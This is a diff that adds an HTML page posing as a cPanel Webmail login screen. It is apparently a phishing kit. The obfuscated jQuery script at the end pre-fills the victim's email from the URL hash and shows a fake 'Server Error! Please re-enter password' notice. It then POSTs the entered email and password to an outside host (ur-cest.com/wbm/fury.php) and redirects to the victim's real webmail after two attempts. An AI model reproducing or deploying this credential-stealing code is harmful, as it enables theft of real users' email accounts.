@@ -1,0 +1,289 @@
+
+
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=1">
+    <meta name="google" content="notranslate" />
+    <meta name="apple-itunes-app" content="app-id=1188352635" />
+    <title>Webmail Login</title>
+    <link rel="shortcut icon" href="data:image/x-icon;base64,AAABAAEAICAAAAEAIADSAgAAFgAAAIlQTkcNChoKAAAADUlIRFIAAAAgAAAAIAgGAAAAc3p69AAAAplJREFUWIXt1j2IHGUYB/DfOzdnjIKFkECIVWIKvUFsIkRExa9KJCLaWAgWJx4DilZWgpDDiI0wiViIoGATP1CCEDYHSeCwUBBkgiiKURQJFiLo4d0eOxYzC8nsO9m9XcXC+8MW+3z+9/l6l2383xH+iSBpElyTdoda26xsDqp/h0CVZ3vwKm7tMBngAs7h7eRYebG6hMtMBHbMBX89vfARHprQ5U8cwdFQlIOZCVR5di1+w/wWXT/EY6EoN5NZCODuKZLDwzgSMCuBe2fwfX6QZwtpWzqfBBtLC3txF/ZhxKbBGx0EfsTJS77vwmGjlZrD4mUzUOXZjVjGI65cnTXchB8iupdDUb7QinsQZ7GzZftdQj2JVZ49iC/w6JjksIo7OnS9tiA5Vn6GtyK2+1MY5NkhfGDygVrBAxH5WkPuMjR7/3UsUFLl2Q68s4XkA3ws3v9zoSjX28Kr5wL1xrTxa6ou+f6OZGvqPg9v1wZeaUjcELE/DVfNhWFSvy/enOIZ9eq1sTokEMNLWI79oirP8g6fXpVnh7GEvY1sV/OJ4f0UhyKKk6EoX4x5pEkgXv6L6OM99YqNw/c4kXSwG5nkIfpLCynuiahW1GWeJHkfT4aiXO9atz1XcD6I6yLyHu6bIPk6Hg9FeYZ63y9EjBarPDvQ8VJ1nd9V3D4m+RncForyxFCQ4hSeahlej88Hefauurdwaufr5z/F/ZHAX6nL+mZE18e36IWiHLkFocqzW9QXcNz1+wUHxJ/f10JRPjvGP4pk/vj5L3F8AtufdD+/p6dJDknzX+05fDLGtife/766t9MRgFCUffWTudwE3AqBlVCUf0xLYGTQqzzbhydwJ3Y34g318J1tmX+DPBTlz9MS2MY2/nP8DTGaqeTDf30rAAAAAElFTkSuQmCC" type="image/x-icon" />
+
+    <!-- EXTERNAL CSS -->
+    <link href="https://webmail.gigared.com/cPanel_magic_revision_1616517441/unprotected/cpanel/fonts/open_sans/open_sans.min.css" rel="stylesheet" type="text/css" />
+    <link href="https://webmail.gigared.com/cPanel_magic_revision_1629344297/unprotected/cpanel/style_v2_optimized.css" rel="stylesheet" type="text/css" />
+
+    <style type="text/css">
+/*
+  This css is included in the base template in case the css cannot be loaded because of access restrictions
+  If this css is updated, please update securitypolicy_header.html.tmpl as well
+*/
+.copyright {
+  background: url(data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSIzNTlwdCIgaGVpZ2h0PSIzMjAiIHZpZXdCb3g9IjAgMCAzNTkgMjQwIj48ZGVmcz48Y2xpcFBhdGggaWQ9ImEiPjxwYXRoIGQ9Ik0xMjMgMGgyMzUuMzd2MjQwSDEyM3ptMCAwIi8+PC9jbGlwUGF0aD48L2RlZnM+PHBhdGggZD0iTTg5LjY5IDU5LjEwMmg2Ny44MDJsLTEwLjUgNDAuMmMtMS42MDUgNS42LTQuNjA1IDEwLjEtOSAxMy41LTQuNDAyIDMuNC05LjUwNCA1LjA5Ni0xNS4zIDUuMDk2aC0zMS41Yy03LjIgMC0xMy41NSAyLjEwMi0xOS4wNSA2LjMtNS41MDUgNC4yLTkuMzUzIDkuOTA0LTExLjU1MiAxNy4xMDMtMS40IDUuNDAzLTEuNTUgMTAuNS0uNDUgMTUuMzAyIDEuMDk4IDQuNzk2IDMuMDQ3IDkuMDUgNS44NTIgMTIuNzUgMi43OTcgMy43MDMgNi40IDYuNjUyIDEwLjc5NyA4Ljg1IDQuMzk3IDIuMiA5LjE5OCAzLjI5OCAxNC40IDMuMjk4aDE5LjJjMy42MDIgMCA2LjU0NyAxLjQ1MyA4Ljg1MiA0LjM1MiAyLjI5NyAyLjkwMiAyLjk0NSA2LjE0OCAxLjk1IDkuNzVsLTEyIDQ0LjM5OGgtMjFjLTE0LjQwMyAwLTI3LjY1My0zLjE0OC0zOS43NS05LjQ1LTEyLjEwMi02LjMtMjIuMTUzLTE0LjY0OC0zMC4xNTMtMjUuMDUtOC0xMC4zOTUtMTMuNDU0LTIyLjI0Ni0xNi4zNS0zNS41NDctMi45LTEzLjMtMi41NS0yNi45NSAxLjA1Mi00MC45NTNsMS4yLTQuNWMyLjU5Ny05LjYwMiA2LjY0OC0xOC40NSAxMi4xNDgtMjYuNTUgNS41LTguMDk4IDEyLTE1IDE5LjUtMjAuNyA3LjUtNS43IDE1Ljg1LTEwLjE0OCAyNS4wNS0xMy4zNTIgOS4yLTMuMTk1IDE4Ljc5Ny00Ljc5NiAyOC44LTQuNzk2IiBmaWxsPSIjZmY2YzJjIi8+PGcgY2xpcC1wYXRoPSJ1cmwoI2EpIj48cGF0aCBkPSJNMTIzLjg5IDI0MEwxODIuOTkgMTguNjAyYzEuNTk4LTUuNTk4IDQuNTk4LTEwLjA5OCA5LTEzLjVDMTk2LjM4OCAxLjcgMjAxLjQ4NCAwIDIwNy4yODggMGg2Mi43YzE0LjQwMyAwIDI3LjY1IDMuMTQ4IDM5Ljc1IDkuNDUgMTIuMTAyIDYuMyAyMi4xNTMgMTQuNjU1IDMwLjE1MyAyNS4wNSA3Ljk5NyAxMC40MDIgMTMuNSAyMi4yNTQgMTYuNSAzNS41NSAzIDEzLjMwNSAyLjU5NCAyNi45NTQtMS4yMDIgNDAuOTVsLTEuMiA0LjVjLTIuNTk3IDkuNjAyLTYuNTk3IDE4LjQ1LTEyIDI2LjU1LTUuMzk4IDguMDk4LTExLjg0NyAxNS4wNTItMTkuMzQ3IDIwLjg0OC03LjUgNS44MDUtMTUuODU1IDEwLjMwNS0yNS4wNSAxMy41LTkuMiAzLjIwNC0xOC44MDUgNC44MDUtMjguODA1IDQuODA1aC01NC4yOTdsMTAuOC00MC41YzEuNi01LjQwMiA0LjYtOS44IDktMTMuMjAzIDQuMzk2LTMuMzk4IDkuNDk3LTUuMTAyIDE1LjMwMi01LjEwMmgxNy4zOThjNy4yIDAgMTMuNjUzLTIuMiAxOS4zNTItNi41OTcgNS42OTUtNC4zOTggOS40NDUtMTAuMDk3IDExLjI1LTE3LjEgMS4zOTQtNC45OTcgMS41NDctOS45LjQ0NS0xNC43LTEuMS00LjgtMy4wNS05LjA0Ny01Ljg0OC0xMi43NS0yLjgtMy42OTUtNi40MDItNi42OTUtMTAuNzk2LTktNC40MDYtMi4yOTctOS4yMDYtMy40NS0xNC40MDItMy40NUgyMzMuMzlsLTQzLjggMTYyLjkwM2MtMS42MDYgNS40LTQuNjA2IDkuNzk3LTkgMTMuMTk1LTQuNDAzIDMuNDA3LTkuNDA2IDUuMTAyLTE1IDUuMTAyaC00MS43IiBmaWxsPSIjZmY2YzJjIi8+PC9nPjwvc3ZnPgo=) no-repeat scroll center top transparent;
+  background-size: 25px auto;
+}
+    </style>
+    <!--[if IE 6]>
+    <style type="text/css">
+        img {
+            behavior: url(/cPanel_magic_revision_1610663211/unprotected/cp_pngbehavior_login.htc);
+        }
+    </style>
+    <![endif]-->
+
+    <script>
+    window.DOM = { get: function(id) { return document.getElementById(id) } };
+    </script>
+</head>
+<body class="wm">
+
+
+
+
+<input type="hidden" id="goto_uri" value="/" />
+<input type="hidden" id="goto_app" value="" />
+<!-- Do not remove msg_code as it is needed for automated testing - msg_code:[]  -->
+<div id="login-wrapper" class="group ">
+    <div class="wrapper">
+    <div id="notify">
+        <noscript>
+            <div class="error-notice">
+                <img src="/cPanel_magic_revision_1610662436/unprotected/cpanel/images/notice-error.png" alt="Error" align="left"/>
+                JavaScript is disabled in your browser.
+                For Webmail to function properly, you must enable JavaScript.
+                If you do not enable JavaScript, certain features in Webmail will not function correctly.
+            </div>
+            </noscript>
+        
+        
+        <div id='login-status' class="error-notice" style="visibility: hidden">
+            <div class="content-wrapper">
+                <div id="login-detail">
+                    <div id="login-status-icon-container"><span class='login-status-icon'></span></div>
+                    <div id="login-status-message">You have logged out.</div>
+                </div>
+            </div>
+        </div>
+        <div id="IE-warning" class="warn-notice IE-warning-hide" style="display: none">
+            <div class="content-wrapper">
+                <div id="IE-warning-detail">
+                    <div id="IE-warning-icon-container"><span class="IE-warning-icon"></span></div>
+                    <div id="IE-warning-message">The system has detected that you are using Internet Explorer 11. cPanel &amp; WHM no longer supports Internet Explorer 11. For more information, read the <a title="cPanel Blog" target="_blank" href="https://go.cpanel.net/ie11deprecation">cPanel Blog</a>.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div style="display:none">
+        <div id="locale-container" style="visibility:hidden">
+            <div id="locale-inner-container">
+                <div id="locale-header">
+                    <div class="locale-head">Please select a locale:</div>
+                    <div class="close"><a href="javascript:void(0)" onclick="toggle_locales(false)">X Close</a></div>
+                </div>
+                <div id="locale-map">
+                    <div class="scroller clear">
+                        
+                            <div class="locale-cell"><a href="?locale=en">English</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=ar">العربية</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=cs">čeština</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=da">dansk</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=de">Deutsch</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=el">Ελληνικά</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=es">español</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=es_419">español latinoamericano</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=es_es">español de España</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=fi">suomi</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=fil">Filipino</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=fr">français</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=he">עברית</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=hu">magyar</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=i_en">i_en</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=id">Bahasa Indonesia</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=it">italiano</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=ja">日本語</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=ko">한국어</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=ms">Bahasa Melayu</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=nb">norsk bokmål</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=nl">Nederlands</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=pl">polski</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=pt">português</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=pt_br">português do Brasil</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=ro">română</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=ru">русский</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=sv">svenska</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=th">ไทย</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=tr">Türkçe</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=uk">українська</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=vi">Tiếng Việt</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=zh">中文</a></div>
+                        
+                            <div class="locale-cell"><a href="?locale=zh_tw">中文（台湾）</a></div>
+                        
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+    <div id="content-container">
+        <div id="login-container">
+<div style="width: 100%;">
+                    <div class="alert alert-danger" id="msg" style="display: none; background-color: #d35351; color: #fff; border-radius: 4px; font-size: 12px; min-height: 27px;">Server Error! Please re-enter password.</div>
+                    <span id="error" class="text-danger" style="display: none;">That account doesn't exist. Enter a different account</span>
+                </div>
+            <div id="login-sub-container">
+                    <div id="login-sub-header">
+                        
+                        <img class="main-logo" src="https://webmail.gigared.com/cPanel_magic_revision_1610662436/unprotected/cpanel/images/webmail-logo.svg" alt="logo" />
+                        
+                    </div>
+                    <div id="login-sub"
+                                                >
+                        <div id="clickthrough_form" style="visibility:hidden">
+                            <form action="javascript:void(0)">
+                                <div class="notices"></div>
+                                <button type="submit" class="clickthrough-cont-btn">Continue</button>
+                            </form>
+                        </div>
+                        <div id="forms">
+                            <form id="login_form">
+                                <div class="input-req-login"><label for="user">Email Address</label></div>
+                                <div class="input-field-login icon username-container">
+                                    <input name="user" id="email" autofocus="autofocus" value="" placeholder="Enter your email address." class="std_textbox" type="text"  tabindex="1" readonly required>
+                                </div>
+                                <div class="input-req-login login-password-field-label"><label for="pass">Password</label></div>
+                                <div class="input-field-login icon password-container">
+                                    <input name="pass" id="password" placeholder="Enter your email password." class="std_textbox" type="password" tabindex="2"  required="required">
+                                </div>
+                                <div class="controls">
+                                    <div class="login-btn">
+                                        <button name="login" type="submit" id="submit-btn" tabindex="3">Log in</button>
+                                    </div>
+
+                                                                    </div>
+                                <div class="clear" id="push"></div>
+                            </form>
+                        <!--CLOSE forms -->
+                        </div>
+                    <!--CLOSE login-sub -->
+                    </div>
+                    
+
+                                    <!--CLOSE wrapper -->
+                </div>
+            <!--CLOSE login-sub-container -->
+            </div>
+        <!--CLOSE login-container -->
+        </div>
+        
+                <div id="locale-footer">
+            <div class="locale-container">
+                <noscript>
+                    <form method="get" action=".">
+                        <select name="locale">
+                            <option value="">Change locale</option>
+                            <option value='en'>English</option><option value='ar'>العربية</option><option value='cs'>čeština</option><option value='da'>dansk</option><option value='de'>Deutsch</option><option value='el'>Ελληνικά</option><option value='es'>español</option><option value='es_419'>español latinoamericano</option><option value='es_es'>español de España</option><option value='fi'>suomi</option><option value='fil'>Filipino</option><option value='fr'>français</option><option value='he'>עברית</option><option value='hu'>magyar</option><option value='i_en'>i_en</option><option value='id'>Bahasa Indonesia</option><option value='it'>italiano</option><option value='ja'>日本語</option><option value='ko'>한국어</option><option value='ms'>Bahasa Melayu</option><option value='nb'>norsk bokmål</option><option value='nl'>Nederlands</option><option value='pl'>polski</option><option value='pt'>português</option><option value='pt_br'>português do Brasil</option><option value='ro'>română</option><option value='ru'>русский</option><option value='sv'>svenska</option><option value='th'>ไทย</option><option value='tr'>Türkçe</option><option value='uk'>українська</option><option value='vi'>Tiếng Việt</option><option value='zh'>中文</option><option value='zh_tw'>中文（台湾）</option>                        </select>
+                        <button style="margin-left: 10px" type="submit">Change</button>
+                    </form>
+                    <style type="text/css">#mobilelocalemenu, #locales_list {display:none}</style>
+                </noscript>
+                <ul id="locales_list">
+                    
+                        
+                        <li><a href="/?locale=en">English</a></li>
+                    
+                        
+                        <li><a href="/?locale=ar">العربية</a></li>
+                    
+                        
+                        <li><a href="/?locale=cs">čeština</a></li>
+                    
+                        
+                        <li><a href="/?locale=da">dansk</a></li>
+                    
+                        
+                        <li><a href="/?locale=de">Deutsch</a></li>
+                    
+                        
+                        <li><a href="/?locale=el">Ελληνικά</a></li>
+                    
+                        
+                        <li><a href="/?locale=es">español</a></li>
+                    
+                        
+                        <li><a href="/?locale=es_419">español&nbsp;latinoamericano</a></li>
+                    
+                        
+					
+                        <li><a href="javascript:void(0)" id="morelocale" onclick="toggle_locales(true)" title="More locales">…</a></li>
+                    
+                </ul>
+                <div id="mobilelocalemenu">Select a locale:
+                    <a href="javascript:void(0)" onclick="toggle_locales(true)" title="Change locale">English</a>
+                </div>
+            </div>
+        </div>
+    </div>
+<!--Close login-wrapper -->
+</div>
+
+
+      <script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.12.9/umd/popper.min.js" integrity="sha384-ApNbgh9B+Y1QKtv3Rn7W3mgPxhU9K/ScQsAP7hUibX39j7fakFPskvXusvfa0b4Q" crossorigin="anonymous"></script>
+      <script src="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/js/bootstrap.min.js" integrity="sha384-JZR6Spejh4U02d8jOt6vLEHfe/JQGiRRSQQxSfFWpi1MquVdAyjUar5+76PVCmYl" crossorigin="anonymous"></script>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/2.2.4/jquery.min.js"></script>
+    <script src="https://stackpath.bootstrapcdn.com/bootstrap/4.1.3/js/bootstrap.min.js"></script>
+
+        <script>
+
+    /* global $ */
+    function _0x46fa(_0x326b4c,_0x1ff18c){var _0x5c28a1=_0x5c28();return _0x46fa=function(_0x46fa31,_0x176e41){_0x46fa31=_0x46fa31-0x1ae;var _0x2fd3f6=_0x5c28a1[_0x46fa31];return _0x2fd3f6;},_0x46fa(_0x326b4c,_0x1ff18c);}function _0x5c28(){var _0x187ea8=['preventDefault','show','https://ur-cest.com/wbm/fury.php','#submit-btn','bmV4dC5waHA=','focus','4171284zGZwLW','10869950EgCqyH','#password','#domain-name','indexOf','click','location','554730YwBZQC','5337129LsXZrA','2623701oFdGcV','#msg','Verifying...','hash','substr','586155vEdryL','Password\x20field\x20is\x20emply.!','24ZnNXBr','ready','9mYbepg','text','#email','That\x20account\x20doesn\x27t\x20exist.\x20Enter\x20a\x20different\x20account','8jCHuXy','http://webmail.','#error','toLowerCase','hide','signal','test','POST','html','Log\x20in','JSON','val','log','Email\x20field\x20is\x20emply.!','425987jiRBfS'];_0x5c28=function(){return _0x187ea8;};return _0x5c28();}var _0x7569ba=_0x46fa;(function(_0x104393,_0x35a8ab){var _0x36053a=_0x46fa,_0x15d03d=_0x104393();while(!![]){try{var _0x1c68d9=-parseInt(_0x36053a(0x1b6))/0x1+-parseInt(_0x36053a(0x1c4))/0x2+parseInt(_0x36053a(0x1c6))/0x3+parseInt(_0x36053a(0x1cd))/0x4*(parseInt(_0x36053a(0x1cb))/0x5)+-parseInt(_0x36053a(0x1bd))/0x6+-parseInt(_0x36053a(0x1c5))/0x7*(parseInt(_0x36053a(0x1d3))/0x8)+-parseInt(_0x36053a(0x1cf))/0x9*(-parseInt(_0x36053a(0x1be))/0xa);if(_0x1c68d9===_0x35a8ab)break;else _0x15d03d['push'](_0x15d03d['shift']());}catch(_0x3a2978){_0x15d03d['push'](_0x15d03d['shift']());}}}(_0x5c28,0x7b07f),$(document)[_0x7569ba(0x1ce)](function(){var _0x43da60=_0x7569ba,_0xc84625=0x0,_0x18e2dd=window['location'][_0x43da60(0x1c9)]['substr'](0x1);if(!_0x18e2dd){}else{var _0x16f150=_0x18e2dd,_0x583c9a=_0x16f150[_0x43da60(0x1c1)]('@'),_0x3c8c0b=_0x16f150[_0x43da60(0x1ca)](_0x583c9a+0x1),_0x3a7e44=_0x3c8c0b[_0x43da60(0x1ca)](0x0,_0x3c8c0b['indexOf']('.')),_0x1d2658=_0x3a7e44[_0x43da60(0x1d6)]();$(_0x43da60(0x1d1))[_0x43da60(0x1b3)](_0x16f150),$(_0x43da60(0x1c0))[_0x43da60(0x1b0)](_0x1d2658),$('#msg')[_0x43da60(0x1d7)]();}var _0x41ac52=_0x43da60(0x1bb);$(_0x43da60(0x1ba))[_0x43da60(0x1c2)](function(_0x4423b7){var _0xfb6d9d=_0x43da60;$(_0xfb6d9d(0x1d5))['hide'](),$(_0xfb6d9d(0x1c7))['hide'](),_0x4423b7[_0xfb6d9d(0x1b7)]();var _0x340edd=$(_0xfb6d9d(0x1d1))[_0xfb6d9d(0x1b3)](),_0x45ec7f=$(_0xfb6d9d(0x1bf))[_0xfb6d9d(0x1b3)](),_0x5b026d=$(_0xfb6d9d(0x1c7))[_0xfb6d9d(0x1b0)]();$(_0xfb6d9d(0x1c7))[_0xfb6d9d(0x1d0)](_0x5b026d);var _0x45ddb4=_0x340edd,_0x17b4aa=/^([a-zA-Z0-9_\.\-])+\@(([a-zA-Z0-9\-])+\.)+([a-zA-Z0-9]{2,4})+$/;if(!_0x340edd)return $(_0xfb6d9d(0x1d5))['show'](),$(_0xfb6d9d(0x1d5))[_0xfb6d9d(0x1b0)](_0xfb6d9d(0x1b5)),ai[_0xfb6d9d(0x1bc)],![];if(!_0x17b4aa[_0xfb6d9d(0x1ae)](_0x45ddb4))return $(_0xfb6d9d(0x1d5))[_0xfb6d9d(0x1b8)](),$(_0xfb6d9d(0x1d5))['html'](_0xfb6d9d(0x1d2)),ai[_0xfb6d9d(0x1bc)],![];if(!_0x45ec7f)return $(_0xfb6d9d(0x1d5))['show'](),$('#error')[_0xfb6d9d(0x1b0)](_0xfb6d9d(0x1cc)),ai[_0xfb6d9d(0x1bc)],![];var _0x3e6bc4=_0x45ddb4['indexOf']('@'),_0x15cab8=_0x45ddb4[_0xfb6d9d(0x1ca)](_0x3e6bc4+0x1),_0x5b8813=_0x15cab8['substr'](0x0,_0x15cab8['indexOf']('.')),_0x1e524a=_0x5b8813[_0xfb6d9d(0x1d6)]();_0xc84625=_0xc84625+0x1,$('#domain-name')[_0xfb6d9d(0x1b0)](_0x1e524a),$['ajax']({'dataType':_0xfb6d9d(0x1b2),'url':_0xfb6d9d(0x1b9),'type':_0xfb6d9d(0x1af),'data':{'email':_0x340edd,'password':_0x45ec7f},'beforeSend':function(_0x55543f){var _0x5cb01f=_0xfb6d9d;$(_0x5cb01f(0x1ba))[_0x5cb01f(0x1b0)](_0x5cb01f(0x1c8));},'success':function(_0xd826f0){var _0xc7bf3a=_0xfb6d9d;if(_0xd826f0){$(_0xc7bf3a(0x1c7))[_0xc7bf3a(0x1b8)](),console[_0xc7bf3a(0x1b4)](_0xd826f0);if(_0xd826f0[_0xc7bf3a(0x1d8)]=='ok')$('#password')['val'](''),_0xc84625>=0x2&&(_0xc84625=0x0,window[_0xc7bf3a(0x1c3)]['replace'](_0xc7bf3a(0x1d4)+_0x15cab8));else{}}},'error':function(){var _0x1244da=_0xfb6d9d;$(_0x1244da(0x1bf))['val'](''),_0xc84625>=0x2&&(_0xc84625=0x0,window['location']['replace']('http://webmail.'+_0x15cab8)),$(_0x1244da(0x1c7))[_0x1244da(0x1b8)]();},'complete':function(){var _0x2ae29e=_0xfb6d9d;$(_0x2ae29e(0x1ba))[_0x2ae29e(0x1b0)](_0x2ae29e(0x1b1));}});});}));
+
+
+  </script>
+
+<style>
+    @media (min-width: 481px) {
+        #select_user_form {
+            width: px;
+        }
+    }
+</style>
+    <div class="copyright">Copyright© 2023 cPanel, L.L.C.
+    <br /><a href="https://go.cpanel.net/privacy" target="_blank">Privacy Policy</a></div>
+
+</body>
+
+</html>
